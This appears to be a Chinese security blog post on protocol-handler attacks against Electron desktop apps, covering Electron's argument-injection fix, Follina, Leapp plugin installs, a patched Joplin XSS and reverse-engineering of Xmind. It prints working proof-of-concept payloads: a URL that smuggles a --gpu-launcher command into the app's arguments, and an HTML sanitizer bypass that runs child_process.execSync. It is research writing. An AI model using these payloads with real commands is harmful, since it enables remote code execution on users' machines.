+<div class="language-plaintext highlighter-rouge"><div class="highlight"><pre class="highlight"><code>notion://" --disable-gpu-sandbox --no-sandbox --gpu-launcher="cmd.exe /c start calc | pause
+</code></pre></div></div>
+
+<p>查點資料後能發現有 <a href="https://www.electronjs.org/blog/protocol-handler-fix">Protocol Handler Vulnerability Fix</a> (CVE-2018-1000006) 這個官方公告，到 GitHub 上能找到對應的 <a href="https://github.com/electron/electron/commit/a250089a40f76726cf5980a1f454e600037835aa">commit</a>，能知道說這邊 Electron 也有特別針對這類攻擊有特別修復:</p>
+
+<div class="language-cpp highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="kt">bool</span> <span class="nf">CheckCommandLineArguments</span><span class="p">(</span><span class="kt">int</span> <span class="n">argc</span><span class="p">,</span> <span class="n">base</span><span class="o">::</span><span class="n">CommandLine</span><span class="o">::</span><span class="n">CharType</span><span class="o">**</span> <span class="n">argv</span><span class="p">)</span> <span class="p">{</span>
+  <span class="k">const</span> <span class="n">base</span><span class="o">::</span><span class="n">CommandLine</span><span class="o">::</span><span class="n">StringType</span> <span class="n">dashdash</span><span class="p">(</span><span class="mi">2</span><span class="p">,</span> <span class="sc">'-'</span><span class="p">);</span>
+  <span class="kt">bool</span> <span class="n">block_blacklisted_args</span> <span class="o">=</span> <span class="nb">false</span><span class="p">;</span>
+  <span class="k">for</span> <span class="p">(</span><span class="kt">int</span> <span class="n">i</span> <span class="o">=</span> <span class="mi">0</span><span class="p">;</span> <span class="n">i</span> <span class="o">&lt;</span> <span class="n">argc</span><span class="p">;</span> <span class="o">++</span><span class="n">i</span><span class="p">)</span> <span class="p">{</span>
+    <span class="k">if</span> <span class="p">(</span><span class="n">argv</span><span class="p">[</span><span class="n">i</span><span class="p">]</span> <span class="o">==</span> <span class="n">dashdash</span><span class="p">)</span>
+      <span class="k">break</span><span class="p">;</span>
+    <span class="k">if</span> <span class="p">(</span><span class="n">block_blacklisted_args</span><span class="p">)</span> <span class="p">{</span>
+      <span class="k">if</span> <span class="p">(</span><span class="n">IsBlacklistedArg</span><span class="p">(</span><span class="n">argv</span><span class="p">[</span><span class="n">i</span><span class="p">]))</span>
+        <span class="k">return</span> <span class="nb">false</span><span class="p">;</span>
+    <span class="p">}</span> <span class="k">else</span> <span class="k">if</span> <span class="p">(</span><span class="n">IsUrlArg</span><span class="p">(</span><span class="n">argv</span><span class="p">[</span><span class="n">i</span><span class="p">]))</span> <span class="p">{</span>
+      <span class="n">block_blacklisted_args</span> <span class="o">=</span> <span class="nb">true</span><span class="p">;</span>
+    <span class="p">}</span>
+  <span class="p">}</span>
+  <span class="k">return</span> <span class="nb">true</span><span class="p">;</span>
+<span class="p">}</span>
+</code></pre></div></div>
+
+<p>簡單來說就是如果 url 參數已經出現過了，那麼就會對後面的參數檢查是否在黑名單中，是的話就直接退出。</p>
+
+<p>而現在在新版的 Electron 還更加激進，只要有個長的像 url 的參數那麼它後面就不能接任何其它參數 (<a href="https://github.com/electron/electron/pull/13039">PR</a>)，例如 <code class="language-plaintext highlighter-rouge">myelectronapp.exe "hello:" "world"</code> 是會直接退出的。</p>
+
+<h4 id="不只網址從-docx-觸發">不只網址：從 docx 觸發</h4>
+
+<p>另外是 protocol handler 的觸發點其實也不只有網址，還有在 Word 中打開一份未知的 docx 文件也是有可能觸發。例如先前有個叫 <a href="https://blog.qualys.com/product-tech/2022/06/14/detect-the-follina-msdt-vulnerability-cve-2022-30190-with-qualys-multi-vector-edr-context-xdr">Follina</a> 的漏洞其實也是 protocol handler 相關漏洞的一種，主要是攻擊 <code class="language-plaintext highlighter-rouge">ms-msdt://</code> 這個 protocol handler。</p>
+
+<p><code class="language-plaintext highlighter-rouge">ms-msdt://</code> 是怎麼觸發漏洞的並不是重點，而是它利用 docx 的去觸發 protocol handler 的機制可以讓這有更廣的攻擊面。</p>
+
+<p>參考現有的 <a href="https://github.com/JohnHammond/msdt-follina">POC</a> 可知它的原理是透過在 docx 嵌入一個 OLE Object，目標指向一個外部的 HTML，而外部 HTML 中包含了一段 JavaScript:</p>
+
+<div class="language-javascript highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="nx">location</span><span class="p">.</span><span class="nx">href</span> <span class="o">=</span> <span class="dl">'</span><span class="s1">ms-msdt://...</span><span class="dl">'</span>
+</code></pre></div></div>
+
+<p>此時只要用 Word 開啟生成出的惡意 docx 就會<strong>直接觸發</strong> protocol handler，和瀏覽器不同的點是它不會有詢問是否要開啟的 popup，因此也會有更廣的攻擊面。</p>
+
+<p>不過實際上操作時會遇到所謂的<strong>受保護的檢視</strong>，所以在一般情況下可能並沒比直接在瀏覽器中觸發好太多。不過有多的一個好處是可以隱藏要開啟的目標應用程式名稱。</p>
+
+<p><img src="/assets/img/blog/20261216/0d12bb8aa3f048ba50d8b3ed9ef3203b.png" alt="" /></p>
+
+<p>例如這個是從 Chrome 開啟 <code class="language-plaintext highlighter-rouge">ms-msdt://</code> 時的警告，看起來自然是比較可疑了一點:</p>
+
+<p><img src="/assets/img/blog/20261216/e0d630fc78bcd86d89ccae0d82baa3d8.png" alt="" /></p>
+
+<h4 id="electron-架構">Electron 架構</h4>
+
+<p>Electron 在後面的範例中佔了不小的比例，而要能有效的對 Electron 應用程式進行攻擊也是需要對 Electron 的架構有一些了解才行。</p>
+
+<p>Electron 主要分成 main process 和 renderer process，透過 IPC 的溝通來達成互動:</p>
+
+<p><img src="/assets/img/blog/20261216/af9a9e3869c2f095e3da3fd85df289ca.png" alt="" /></p>
+
+<p>main process 是在 V8 引擎上執行的 node.js，而 renderer process 是 Chromium，裡面處理所有 HTML/CSS 和 client-side JS 的操作。</p>
+
+<p>在 Electron 中 main process 在新增 renderer 的時候可以決定要不要開放 node.js API 給 renderer process (<code class="language-plaintext highlighter-rouge">BrowserWindow</code>)，這個功能叫做 <code class="language-plaintext highlighter-rouge">nodeIntegration</code>。開啟狀態下時 renderer process 就能透過 <code class="language-plaintext highlighter-rouge">require</code> 操作任何的 node.js modules，所以也就有自由在 host 執行程式碼的權限。</p>
+
+<p>當 <code class="language-plaintext highlighter-rouge">nodeIntegration</code> 關閉時 renderer process 的表現就比較像一般的瀏覽器一樣，沒有 OS 的 api 可以呼叫。不過為了要和 main process 溝通，勢必要有方法能 expose IPC bridge 給 client-side JS。為了解決這個問題就有了 <code class="language-plaintext highlighter-rouge">preload</code> 的功能。</p>
+
+<p><code class="language-plaintext highlighter-rouge">preload</code> 和 <code class="language-plaintext highlighter-rouge">nodeIntegration</code> 一樣是一個選項，它的值是一個 JS file path，每次當 renderer 載入新頁面時 Electron 會在 renderer 中的一個隔離出來的環境下執行 <code class="language-plaintext highlighter-rouge">preload</code>。<code class="language-plaintext highlighter-rouge">preload</code> 在預設情況下 (<code class="language-plaintext highlighter-rouge">sandbox: true</code>) 擁有一個被閹割過的 <code class="language-plaintext highlighter-rouge">require</code>，可以存取部分的 node.js 和 electron modules，也能 expose 一些物件或是 api 給 client-side JS，其中也包括 IPC bridge 的部分。</p>
+
+<p>不過在舊版 Electron 的實作中 preload script 跑的那個<strong>隔離出來的環境</strong>其實沒有想像中的隔離，實際上它還是和 client-side JS 部分是共用 <code class="language-plaintext highlighter-rouge">Object</code>, <code class="language-plaintext highlighter-rouge">Function</code> 等基本物件的。這就有了個問題，就是 client-side 可以透過修改一些內建物件的行為(例如 <code class="language-plaintext highlighter-rouge">Function.prototype.call = function() { ... }</code>) 去影響 preload script 的執行。這就導致 client-side 有可能拿到原本只有 preload script 才能碰的高權限 api (e.g. <code class="language-plaintext highlighter-rouge">require</code>)。</p>
+
+<p>為了解決這個問題 <code class="language-plaintext highlighter-rouge">contextIsolation</code> 就出現了，啟用時它會把 preload 跑在另一個完全隔離的環境 (但還是在 renderer process 中)，此時修改內建物件的行為就不再會影響 preload script 了。</p>
+
+<h3 id="electron-應用程式">Electron 應用程式</h3>
+
+<h4 id="leapp">Leapp</h4>
+
+<p>這邊會透過 <a href="https://github.com/Noovolari/leapp">leapp</a> 介紹一個簡單的例子，它具體來說不是個 bug 而是個 feature，但實際上卻能造成一些安全上的問題。</p>
+
+<p>leapp 是個基於 Electron 寫的一個桌面應用程式，主要功能是用來管理 AWS, Azure 等雲端平台的一些認證資訊方面的操作。在它的官網可以找到 <a href="https://www.leapp.cloud/plugins">Plugins</a> 頁面，點擊頁面上的 Install 按鈕時瀏覽器會詢問是否要開啟 leapp:</p>
+
+<p><img src="/assets/img/blog/20261216/c48fd1404d0bdd33591dbba17a175faa.png" alt="" /></p>
+
+<p>一旦按下開啟就會打開 leapp，而 leapp 此時就會自動安裝選定的 plugin 到電腦上。在原本 Plugins 的頁面上把滑鼠放到 Install 上也能看到它的連結目標是個 <code class="language-plaintext highlighter-rouge">leapp://...</code> 格式的 url:</p>
+
+<p><img src="/assets/img/blog/20261216/956f9c4a4a94a65d0b87a008de38b364.png" alt="" /></p>
+
+<p>在 Windows 下這個是透過去 registry 中 <code class="language-plaintext highlighter-rouge">HKEY_CLASSES_ROOT\leapp\shell\open\command</code> 底下找到要啟動的目標，然後把其中的 <code class="language-plaintext highlighter-rouge">%1</code> 換為 <code class="language-plaintext highlighter-rouge">leapp://...</code> 的 url 之後去啟動目標 exe。而 Electron 中在 Windows 底下根據<a href="https://www.electronjs.org/docs/latest/tutorial/launch-app-from-url-in-another-app#windows-code">官方文件</a>會觸發的是 <code class="language-plaintext highlighter-rouge">second-instance</code> event，而目標的 url 就在 <code class="language-plaintext highlighter-rouge">commandLine</code> 之中。</p>
+
+<p>在 leapp 的 GitHub 上也能找到對應的 <a href="https://github.com/Noovolari/leapp/blob/568fef793238733f1e11742622632ccf997aaa9e/packages/desktop-app/electron/main.ts#L285-L308">handler</a>，可知它在接收到 url 之後會把 <code class="language-plaintext highlighter-rouge">leapp://</code> 的開頭去掉，然後透過 <code class="language-plaintext highlighter-rouge">PLUGIN_URL</code> event 送到 renderer 去處理:</p>
+
+<div class="language-javascript highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="nx">win</span><span class="p">.</span><span class="nx">webContents</span><span class="p">.</span><span class="nx">send</span><span class="p">(</span><span class="dl">"</span><span class="s2">PLUGIN_URL</span><span class="dl">"</span><span class="p">,</span> <span class="nx">argv</span><span class="p">[</span><span class="nx">argv</span><span class="p">.</span><span class="nx">length</span><span class="o">-</span><span class="mi">1</span><span class="p">]?.</span><span class="nx">split</span><span class="p">(</span><span class="dl">"</span><span class="s2">leapp://</span><span class="dl">"</span><span class="p">)[</span><span class="mi">1</span><span class="p">]);</span>
+</code></pre></div></div>
+
+<p>所以只要搜尋 <code class="language-plaintext highlighter-rouge">PLUGIN_URL</code> 就能找到 renderer 中的 <a href="https://github.com/Noovolari/leapp/blob/568fef793238733f1e11742622632ccf997aaa9e/packages/desktop-app/src/app/app.component.ts#L285-L287">handler</a>:</p>
+
+<div class="language-javascript highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="nx">ipc</span><span class="p">.</span><span class="nx">on</span><span class="p">(</span><span class="dl">"</span><span class="s2">PLUGIN_URL</span><span class="dl">"</span><span class="p">,</span> <span class="p">(</span><span class="nx">_</span><span class="p">,</span> <span class="nx">url</span><span class="p">)</span> <span class="o">=&gt;</span> <span class="p">{</span>
+    <span class="k">this</span><span class="p">.</span><span class="nx">pluginManagerService</span><span class="p">.</span><span class="nx">installPlugin</span><span class="p">(</span><span class="nx">url</span><span class="p">);</span>
+<span class="p">});</span>
+</code></pre></div></div>
+
+<p>可見它會把 url 傳到 <a href="https://github.com/Noovolari/leapp/blob/568fef793238733f1e11742622632ccf997aaa9e/packages/core/src/plugin-sdk/plugin-manager-service.ts#L157"><code class="language-plaintext highlighter-rouge">installPlugin</code></a> 中:</p>
+
+<div class="language-javascript highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="k">async</span> <span class="nx">installPlugin</span><span class="p">(</span><span class="nx">url</span><span class="p">:</span> <span class="nx">string</span><span class="p">):</span> <span class="nb">Promise</span><span class="o">&lt;</span><span class="k">void</span><span class="o">&gt;</span> <span class="p">{</span>
+    <span class="kd">const</span> <span class="nx">packageName</span> <span class="o">=</span> <span class="nx">url</span><span class="p">.</span><span class="nx">replace</span><span class="p">(</span><span class="dl">"</span><span class="s2">leapp://</span><span class="dl">"</span><span class="p">,</span> <span class="dl">""</span><span class="p">);</span>
+    <span class="kd">const</span> <span class="nx">pluginsDir</span> <span class="o">=</span> <span class="k">this</span><span class="p">.</span><span class="nx">nativeService</span><span class="p">.</span><span class="nx">os</span><span class="p">.</span><span class="nx">homedir</span><span class="p">()</span> <span class="o">+</span> <span class="dl">"</span><span class="s2">/.Leapp/plugins</span><span class="dl">"</span><span class="p">;</span>
+
+    <span class="k">this</span><span class="p">.</span><span class="nx">logService</span><span class="p">.</span><span class="nx">log</span><span class="p">(</span><span class="k">new</span> <span class="nx">LoggedEntry</span><span class="p">(</span><span class="s2">`We are ready to install Plugin </span><span class="p">${</span><span class="nx">packageName</span><span class="p">}</span><span class="s2">, please wait...`</span><span class="p">,</span> <span class="k">this</span><span class="p">,</span> <span class="nx">LogLevel</span><span class="p">.</span><span class="nx">info</span><span class="p">,</span> <span class="kc">true</span><span class="p">));</span>
+
+    <span class="kd">const</span> <span class="nx">npmMetadata</span> <span class="o">=</span> <span class="k">await</span> <span class="k">this</span><span class="p">.</span><span class="nx">http</span><span class="p">.</span><span class="kd">get</span><span class="p">(</span><span class="s2">`https://registry.npmjs.org/</span><span class="p">${</span><span class="nx">packageName</span><span class="p">}</span><span class="s2">`</span><span class="p">,</span> <span class="p">{</span> <span class="na">responseType</span><span class="p">:</span> <span class="dl">"</span><span class="s2">json</span><span class="dl">"</span> <span class="p">}).</span><span class="nx">toPromise</span><span class="p">();</span>
+    <span class="k">if</span> <span class="p">(</span><span class="o">!</span><span class="nx">npmMetadata</span><span class="p">[</span><span class="dl">"</span><span class="s2">keywords</span><span class="dl">"</span><span class="p">]</span> <span class="o">||</span> <span class="o">!</span><span class="nx">npmMetadata</span><span class="p">[</span><span class="dl">"</span><span class="s2">keywords</span><span class="dl">"</span><span class="p">].</span><span class="nx">includes</span><span class="p">(</span><span class="dl">"</span><span class="s2">leapp-plugin</span><span class="dl">"</span><span class="p">))</span> <span class="p">{</span>
+        <span class="k">throw</span> <span class="k">new</span> <span class="nx">LoggedException</span><span class="p">(</span><span class="s2">`</span><span class="p">${</span><span class="nx">npmMetadata</span><span class="p">[</span><span class="dl">"</span><span class="s2">name</span><span class="dl">"</span><span class="p">]}</span><span class="s2"> is not a Leapp plugin`</span><span class="p">,</span> <span class="k">this</span><span class="p">,</span> <span class="nx">LogLevel</span><span class="p">.</span><span class="nx">error</span><span class="p">,</span> <span class="kc">true</span><span class="p">);</span>
+    <span class="p">}</span>
+    <span class="kd">const</span> <span class="nx">version</span> <span class="o">=</span> <span class="nx">npmMetadata</span><span class="p">[</span><span class="dl">"</span><span class="s2">dist-tags</span><span class="dl">"</span><span class="p">].</span><span class="nx">latest</span><span class="p">;</span>
+    <span class="kd">const</span> <span class="nx">tarballUrl</span> <span class="o">=</span> <span class="nx">npmMetadata</span><span class="p">.</span><span class="nx">versions</span><span class="p">[</span><span class="nx">version</span><span class="p">].</span><span class="nx">dist</span><span class="p">.</span><span class="nx">tarball</span><span class="p">;</span>
+    <span class="kd">const</span> <span class="nx">tarballPathComponents</span> <span class="o">=</span> <span class="nx">tarballUrl</span><span class="p">.</span><span class="nx">split</span><span class="p">(</span><span class="dl">"</span><span class="s2">/</span><span class="dl">"</span><span class="p">);</span>
+    <span class="kd">const</span> <span class="nx">tarballFileName</span> <span class="o">=</span> <span class="nx">tarballPathComponents</span><span class="p">[</span><span class="nx">tarballPathComponents</span><span class="p">.</span><span class="nx">length</span> <span class="o">-</span> <span class="mi">1</span><span class="p">];</span>
+    <span class="kd">const</span> <span class="nx">tarballBuffer</span> <span class="o">=</span> <span class="k">await</span> <span class="k">this</span><span class="p">.</span><span class="nx">http</span><span class="p">.</span><span class="kd">get</span><span class="p">(</span><span class="nx">tarballUrl</span><span class="p">,</span> <span class="p">{</span> <span class="na">responseType</span><span class="p">:</span> <span class="dl">"</span><span class="s2">arraybuffer</span><span class="dl">"</span> <span class="p">}).</span><span class="nx">toPromise</span><span class="p">();</span>
+    <span class="kd">const</span> <span class="nx">tarballFilePath</span> <span class="o">=</span> <span class="k">this</span><span class="p">.</span><span class="nx">nativeService</span><span class="p">.</span><span class="nx">path</span><span class="p">.</span><span class="nx">join</span><span class="p">(</span><span class="nx">pluginsDir</span><span class="p">,</span> <span class="nx">tarballFileName</span><span class="p">);</span>
+    <span class="k">this</span><span class="p">.</span><span class="nx">nativeService</span><span class="p">.</span><span class="nx">fs</span><span class="p">.</span><span class="nx">writeFileSync</span><span class="p">(</span><span class="nx">tarballFilePath</span><span class="p">,</span> <span class="nx">Buffer</span><span class="p">.</span><span class="k">from</span><span class="p">(</span><span class="nx">tarballBuffer</span><span class="p">));</span>
+
+    <span class="kd">const</span> <span class="nx">pluginDir</span> <span class="o">=</span> <span class="k">this</span><span class="p">.</span><span class="nx">nativeService</span><span class="p">.</span><span class="nx">path</span><span class="p">.</span><span class="nx">join</span><span class="p">(</span><span class="nx">pluginsDir</span><span class="p">,</span> <span class="nx">packageName</span><span class="p">);</span>
+    <span class="k">await</span> <span class="k">this</span><span class="p">.</span><span class="nx">nativeService</span><span class="p">.</span><span class="nx">fs</span><span class="p">.</span><span class="nx">remove</span><span class="p">(</span><span class="nx">pluginDir</span><span class="p">);</span>
+    <span class="k">await</span> <span class="k">this</span><span class="p">.</span><span class="nx">nativeService</span><span class="p">.</span><span class="nx">fs</span><span class="p">.</span><span class="nx">ensureDir</span><span class="p">(</span><span class="nx">pluginDir</span><span class="p">);</span>
+
+    <span class="k">await</span> <span class="k">this</span><span class="p">.</span><span class="nx">nativeService</span><span class="p">.</span><span class="nx">tar</span><span class="p">.</span><span class="nx">x</span><span class="p">({</span>
+        <span class="na">file</span><span class="p">:</span> <span class="nx">tarballFilePath</span><span class="p">,</span>
+        <span class="na">strip</span><span class="p">:</span> <span class="mi">1</span><span class="p">,</span>
+        <span class="p">[</span><span class="dl">"</span><span class="s2">C</span><span class="dl">"</span><span class="p">]:</span> <span class="nx">pluginDir</span><span class="p">,</span>
+    <span class="p">});</span>
+
+    <span class="k">await</span> <span class="k">this</span><span class="p">.</span><span class="nx">nativeService</span><span class="p">.</span><span class="nx">fs</span><span class="p">.</span><span class="nx">remove</span><span class="p">(</span><span class="nx">tarballFilePath</span><span class="p">);</span>
+    <span class="k">this</span><span class="p">.</span><span class="nx">logService</span><span class="p">.</span><span class="nx">log</span><span class="p">(</span><span class="k">new</span> <span class="nx">LoggedEntry</span><span class="p">(</span><span class="s2">`Plugin </span><span class="p">${</span><span class="nx">packageName</span><span class="p">}</span><span class="s2"> installed correctly.`</span><span class="p">,</span> <span class="k">this</span><span class="p">,</span> <span class="nx">LogLevel</span><span class="p">.</span><span class="nx">info</span><span class="p">,</span> <span class="kc">true</span><span class="p">));</span>
+<span class="p">}</span>
+</code></pre></div></div>
+
+<p>這邊可看出它會對傳入的 <code class="language-plaintext highlighter-rouge">packageName</code> 去 npmjs 找尋是否有對應的 package，並檢查 keywords 中是否有 <code class="language-plaintext highlighter-rouge">leapp-plugin</code>。是的話就從 npm 上下載 tarball 並解壓縮到 plugin 資料中。另外在同個檔案還能看到它有 loadPlugin 部分的程式碼，裡面雖然看似是有在載入 plugin 前對 plugin 做些驗證，但實際上這個功能卻是<a href="https://github.com/Noovolari/leapp/blob/568fef793238733f1e11742622632ccf997aaa9e/packages/core/src/models/constants.ts#L60">關閉</a>的狀況。</p>
+
+<p>因此惡意的攻擊者可以參考<a href="https://github.com/Noovolari/leapp-plugin-template">官方教學</a>在 npm 上上傳 plugin，然後只要在網頁中嵌入 <code class="language-plaintext highlighter-rouge">leapp://my-malicious-plugin</code> 之類的網址，然後只要有人安裝了 leapp 並點了連結就會觸發了。</p>
+
+<h4 id="joplin">Joplin</h4>
+
+<p>這邊會介紹一個可以經由 protocol handler 觸發的 XSS，而達成 RCE 的案例，目標是 <a href="https://joplinapp.org/">Joplin</a>，一個基於 Electron 的筆記軟體。</p>
+
+<p>參考官方文件 <a href="https://joplinapp.org/external_links/">External URL links</a> 可知 Joplin 有支援 <code class="language-plaintext highlighter-rouge">joplin://x-callback-url/openNote?id=&lt;note id&gt;</code> 等其他幾個相同格式的 deep link。</p>
+
+<p>至於要找尋它真正是怎麼 handle url 的方法和技巧也不難，以 Electron 來說就是尋找 <code class="language-plaintext highlighter-rouge">second-instance</code> 或是 <code class="language-plaintext highlighter-rouge">open-url</code> (MacOS 下的 url protocol handler) 等的字串，然後一層一層追下去就行了。以 Joplin 來說不管是哪個都會找到 <a href="https://github.com/laurent22/joplin/blob/9f012583412b98cc13836f7cd6b8e1045e39c995/packages/app-desktop/ElectronAppWrapper.ts#L378-L382"><code class="language-plaintext highlighter-rouge">openCallbackUrl</code></a> 函數，它會把 url 傳到 renderer 的 <code class="language-plaintext highlighter-rouge">openCallbackUrl</code> handler 之處。</p>
+
+<p>找到 <a href="https://github.com/laurent22/joplin/blob/9f012583412b98cc13836f7cd6b8e1045e39c995/packages/app-desktop/gui/MainScreen/MainScreen.tsx#L175-L178">MainScreen#openCallbackUrl</a> 之後可知它會 parse url 把 url <code class="language-plaintext highlighter-rouge">pathname</code> 中斜線分隔的最後一段當作 <code class="language-plaintext highlighter-rouge">commandName</code>，而另外取 query string 中的 <code class="language-plaintext highlighter-rouge">id</code> 當作 <code class="language-plaintext highlighter-rouge">args</code> 參數傳入 <a href="https://github.com/laurent22/joplin/blob/9f012583412b98cc13836f7cd6b8e1045e39c995/packages/lib/services/CommandService.ts#L241-L249">CommandService#execute</a> 中。</p>
+
+<p>這邊會發現 <code class="language-plaintext highlighter-rouge">commandByName</code> 裡面會查表找 command 是否存在，而要純靠靜態看 code 找出它到底有哪些 command 在上面不是很容易，所以到這邊可以改用動態分析的方式查找。以 Joplin 來說這是很簡單的，只要打開 Joplin 在選單的 Help &gt; Toggle development tools 點一下就會彈出一個 Chromium DevTools 供你 debug。</p>
+
+<p>然後這邊可以開啟 Search 的分頁搜尋比較可能定位到那個函數的關鍵字，例如 <code class="language-plaintext highlighter-rouge">Cannot execute a command without a runtime</code> 這種錯誤訊息就很適合，之後在要中斷的地方下 breakpoint 後用 Win+R 執行 <code class="language-plaintext highlighter-rouge">joplin://x-callback-url/test?id=1234</code> 就能觸發中斷點了。</p>
+
+<p><img src="/assets/img/blog/20261216/a918ca298607a24ccadabde7a9366cd4.png" alt="" /></p>
+
+<p>在視窗的右側可以找到查看變數的地方，而這邊的目標就是那個 command 的表，也就是 <code class="language-plaintext highlighter-rouge">this.commands_</code>，展開來就能發現有很多額外的指令可以使用。接下來就是找到感覺可能有機會利用的指令，找到它底下的 <code class="language-plaintext highlighter-rouge">runtime.execute</code> 函數就能知道它究竟是在做什麼了。</p>
+
+<p>其中有個 <code class="language-plaintext highlighter-rouge">newNote</code> 的指令所做的事就如它的名字所示的一樣，新增一個 note 而已。不過它是可以額外接受一個參數當作新 note 的內容的，所以 <code class="language-plaintext highlighter-rouge">joplin://x-callback-url/newNote?id=helloworld</code> 就會新增一個 note 以 <code class="language-plaintext highlighter-rouge">helloworld</code> 當作 markdown 內容。</p>
+
+<p>看到可以自由插入 markdown 時我的第一想法就是 — 它能不能 XSS? 因為在 DevTools 中的 console 輸入 <code class="language-plaintext highlighter-rouge">require</code> 會發現 Joplin 是有啟用 <code class="language-plaintext highlighter-rouge">nodeIntegration</code> 的，也就是說 XSS == RCE。所以我就去研究了它做 <a href="https://github.com/laurent22/joplin/blob/v2.10.18/packages/renderer/htmlUtils.ts#L147">html sanitize</a> 的方式，然後果真有發現到一個可以繞過它 sanitizer 的 payload:</p>
+
+<div class="language-html highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="nt">&lt;div&gt;&lt;svg&gt;&lt;style&gt;</span><span class="o">&lt;/</span><span class="nt">svg</span><span class="o">&gt;&lt;</span><span class="nt">iframe</span> <span class="nt">srcdoc</span><span class="o">=</span><span class="err">"</span><span class="o">&lt;</span><span class="nt">script</span><span class="o">&gt;</span><span class="nt">top</span><span class="nc">.require</span><span class="o">(</span><span class="s2">'child_process'</span><span class="o">)</span><span class="nc">.execSync</span><span class="o">(</span><span class="s2">'calc'</span><span class="o">)&lt;/</span><span class="nt">script</span><span class="o">&gt;</span><span class="err">"</span><span class="o">&gt;&lt;/</span><span class="nt">iframe</span><span class="o">&gt;&lt;/</span><span class="nt">div</span><span class="o">&gt;</span>
+</code></pre></div></div>
+
+<blockquote>
+  <p>這邊主要是利用 <code class="language-plaintext highlighter-rouge">style</code> tag 中的內容按 html 標準解析就算遇到 <code class="language-plaintext highlighter-rouge">&lt;</code> 等字元都還是能當 plaintext 處理的性質，結合 <code class="language-plaintext highlighter-rouge">svg</code> tag 是按照類似 XML 較嚴格的方式來解析 markup 來繞過的</p>
+</blockquote>
+
+<p>所以只要把這個 XSS payload 放到 <code class="language-plaintext highlighter-rouge">joplin://x-callback-url/newNote?id=</code> 後面，然後一旦透過 protocol handler 新增了 note 就會觸發 XSS，然後執行那段 js 彈出計算機。</p>
+
+<p><img src="/assets/img/blog/20261216/44755660d7773536587df0e7559b5790.gif" alt="" /></p>
+
+<p>目前這個漏洞已經在 <a href="https://github.com/laurent22/joplin/releases/tag/v2.10.19">v2.10.19</a> 修復了，相關的 commit 是 <a href="https://github.com/laurent22/joplin/commit/b26bc9ed5f16ff9bbd7a8fb8cc4942e461a9827a">Desktop: Security: Fixed possible XSS injection</a>。</p>
+
+<h4 id="xmind">Xmind</h4>
+
+<p><a href="https://xmind.app/">Xmind</a> 是一個心智圖軟體，目前的最新版也是一個 Electron 的桌面應用程式，不過是閉源的所以沒辦法直接看到程式碼，而且它也不允許開啟 DevTools 的功能。不過要逆向一個 Electron 寫的應用程式其實也有很多技巧可以利用，例如 Electron 官方就有記載 <a href="https://www.electronjs.org/docs/latest/api/command-line-switches">Supported Command Line Switches</a>，裡面很多的 flags 其實在許多的第三方 Electron 應用程式下都是有用的，其中最有用的兩個應該是</p>
+
+<ul>
+  <li>–remote-debugging-port=port</li>
+  <li>–inspect[=[host:]port]</li>
+</ul>
+
+<p>前者是能讓你 debug Electron renderer 部分的程式碼的，這部分和在 Electron 中透過 F12, Ctrl-Shift-I 或是選單開啟的 DevTools 是等價的，而後者是可以 debug Electron main process 用的。例如以 debug Xmind 來說可以找到 <code class="language-plaintext highlighter-rouge">Xmind.exe</code> 的路徑，然後執行:</p>
+
+<div class="language-powershell highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="o">&amp;</span><span class="s2">"C:\path\to\xmind\Xmind.exe"</span><span class="w"> </span><span class="nt">--remote-debugging-port</span><span class="o">=</span><span class="mi">9222</span><span class="w"> </span><span class="nt">--inspect</span><span class="o">=</span><span class="mi">9229</span><span class="w">
+</span></code></pre></div></div>
+
+<p>此時開啟一個 Chromium 的瀏覽器打開 <code class="language-plaintext highlighter-rouge">chrome://inspect/</code> 頁面並等一會就能看到類似這樣的畫面:</p>
+
+<p><img src="/assets/img/blog/20261216/e8048d23df62dacc72bc04c75b40b958.png" alt="" /></p>
+
+<p>上面的四個是 renderer processes，而最下面那個是 Electron main process，點擊 inspect 按鈕就可以 debug 了。不過以 Xmind 來說 要動態 debug main process 其實是很難的，因為在 Console 分頁可以發現有很多從 <code class="language-plaintext highlighter-rouge">evalmachine.&lt;anonymous&gt;:1</code> log 出來的訊息，點進去什麼 code 都看不到，這是因為它的 main process 跑的其實是 v8 bytecode，所以是沒辦法很簡單的做逆向的。</p>
+
+<p>所以這邊也有個靜態處理的方法，首先是到 Xmind 的安裝資料夾找到一個 <code class="language-plaintext highlighter-rouge">resources</code> 的資料夾，複製一份出來之後在裡面利用 <code class="language-plaintext highlighter-rouge">npx asar extract app.asar ../app_asar</code> 可以解壓出一些檔案，其中有個 <code class="language-plaintext highlighter-rouge">main/main.bytecode</code> 的檔案就是 main process 中跑的程式，但就如前面所說是 v8 bytecode，所以逆向處理不好做。</p>
+
+<p>不過我這邊直接透過 <code class="language-plaintext highlighter-rouge">strings</code> 在裡面找到了一些有趣的字串:</p>
+
+<div class="language-plaintext highlighter-rouge"><div class="highlight"><pre class="highlight"><code>POST /custom-url/xmind-zen/editor/open-file
+POST /custom-url/xmind-zen/editor/open-url
+POST /custom-url/xmind-zen/editor/import-file
+POST /custom-url/xmind-zen/preferences
+POST /custom-url/xmind-zen/feedback
+POST /custom-url/xmind-zen/about
+</code></pre></div></div>
+
+<p>從這邊直接猜它和 url protocol <code class="language-plaintext highlighter-rouge">xmind-zen://</code> 有關，配合 main process log 出來的資訊可以發現它確實有這幾個 url 存在，但還不知道怎麼使用這幾個 url:</p>
+
+<ul>
+  <li><code class="language-plaintext highlighter-rouge">xmind-zen://editor/open-file</code></li>
+  <li><code class="language-plaintext highlighter-rouge">xmind-zen://editor/open-url</code></li>
+  <li><code class="language-plaintext highlighter-rouge">xmind-zen://editor/import-file</code></li>
+</ul>
+
+<p>這邊有個技巧是可以去官網找找有沒有相關的觸發點存在，例如 Xmind 官方有個 <a href="https://xmind.app/share/">Mindmap Gallery</a> 可以看到別人做的心智圖，隨便點一個打開可以在右上角的選單找到一個 <strong>Open With App</strong> 文字，點擊之後允許開啟 Xmind 就會發現在網站上顯示的 mindmap 就已經出現在新開啟的視窗中了，且 main process 的 log 還顯示了它開啟的 url 是什麼:</p>
+
+<div class="language-plaintext highlighter-rouge"><div class="highlight"><pre class="highlight"><code>xmind-zen://editor/open-url?url=A_S3_URL
+</code></pre></div></div>
+
